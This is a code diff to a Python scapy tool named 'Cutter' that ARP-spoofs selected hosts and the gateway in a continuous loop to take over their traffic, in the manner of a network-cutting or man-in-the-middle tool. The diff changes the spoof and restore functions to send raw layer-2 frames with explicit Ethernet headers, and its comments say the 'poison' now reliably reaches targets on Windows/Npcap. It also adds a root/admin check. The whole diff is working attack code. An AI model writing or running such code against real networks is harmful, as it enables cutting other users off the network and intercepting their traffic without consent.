@@ -25,11 +25,24 @@ from scapy.all import (  # noqa: E402
     conf,
     get_if_addr,
     get_if_hwaddr,
-    send,
+    sendp,
     srp,
 )
 
 BROADCAST_MAC = "ff:ff:ff:ff:ff:ff"
+
+
+def is_elevated() -> bool:
+    """True if the current process has admin/root rights (needed for raw sends)."""
+    try:
+        import ctypes
+        return bool(ctypes.windll.shell32.IsUserAnAdmin())  # type: ignore[attr-defined]
+    except Exception:
+        try:
+            import os
+            return os.geteuid() == 0  # type: ignore[attr-defined]
+        except Exception:
+            return False
 
 
 @dataclass
@@ -174,21 +187,31 @@ def in_subnet(ip: str, net: NetworkInfo) -> bool:
 # --------------------------------------------------------------------------- #
 
 
-def _send_spoof(target_ip: str, target_mac: str, spoof_ip: str, iface: str) -> None:
-    """Tell ``target`` that ``spoof_ip`` lives at *our* MAC (ARP reply, op=2)."""
-    send(
-        ARP(op=2, pdst=target_ip, hwdst=target_mac, psrc=spoof_ip),
+def _send_spoof(target_ip: str, target_mac: str, spoof_ip: str,
+                our_mac: str, iface: str) -> None:
+    """Tell ``target`` that ``spoof_ip`` lives at *our* MAC (ARP reply, op=2).
+
+    Sent at layer 2 (``sendp``) with an explicit Ethernet header so the frame is
+    unicast straight to the target's NIC. Scapy's L3 ``send`` does not set the
+    Ethernet destination reliably on Windows/Npcap, so the poison often never
+    arrives — ``sendp`` fixes that.
+    """
+    sendp(
+        Ether(src=our_mac, dst=target_mac)
+        / ARP(op=2, psrc=spoof_ip, hwsrc=our_mac, pdst=target_ip, hwdst=target_mac),
         iface=iface,
         verbose=0,
     )
 
 
 def _send_restore(
-    dest_ip: str, dest_mac: str, source_ip: str, source_mac: str, iface: str, count: int = 5
+    dest_ip: str, dest_mac: str, source_ip: str, source_mac: str,
+    our_mac: str, iface: str, count: int = 5
 ) -> None:
     """Re-advertise the correct ``source_ip -> source_mac`` mapping to ``dest``."""
-    send(
-        ARP(op=2, pdst=dest_ip, hwdst=dest_mac, psrc=source_ip, hwsrc=source_mac),
+    sendp(
+        Ether(src=our_mac, dst=dest_mac)
+        / ARP(op=2, pdst=dest_ip, hwdst=dest_mac, psrc=source_ip, hwsrc=source_mac),
         iface=iface,
         count=count,
         verbose=0,
@@ -248,10 +271,12 @@ class Cutter:
         while not self._stop.is_set():
             for t in self.targets:
                 # Target thinks we are the gateway.
-                _send_spoof(t.ip, t.mac, self.net.gateway_ip, self.net.iface)
+                _send_spoof(t.ip, t.mac, self.net.gateway_ip,
+                            self.net.my_mac, self.net.iface)
                 # Gateway thinks we are the target.
                 _send_spoof(
-                    self.net.gateway_ip, self.net.gateway_mac, t.ip, self.net.iface  # type: ignore[arg-type]
+                    self.net.gateway_ip, self.net.gateway_mac, t.ip,  # type: ignore[arg-type]
+                    self.net.my_mac, self.net.iface,
                 )
             self._stop.wait(self.interval)
 
@@ -264,10 +289,12 @@ class Cutter:
     def restore_all(self) -> None:
         for t in self.targets:
             _send_restore(
-                t.ip, t.mac, self.net.gateway_ip, self.net.gateway_mac, self.net.iface  # type: ignore[arg-type]
+                t.ip, t.mac, self.net.gateway_ip, self.net.gateway_mac,  # type: ignore[arg-type]
+                self.net.my_mac, self.net.iface,
             )
             _send_restore(
-                self.net.gateway_ip, self.net.gateway_mac, t.ip, t.mac, self.net.iface  # type: ignore[arg-type]
+                self.net.gateway_ip, self.net.gateway_mac, t.ip, t.mac,  # type: ignore[arg-type]
+                self.net.my_mac, self.net.iface,
             )
 
     # -- context manager ---------------------------------------------------- #
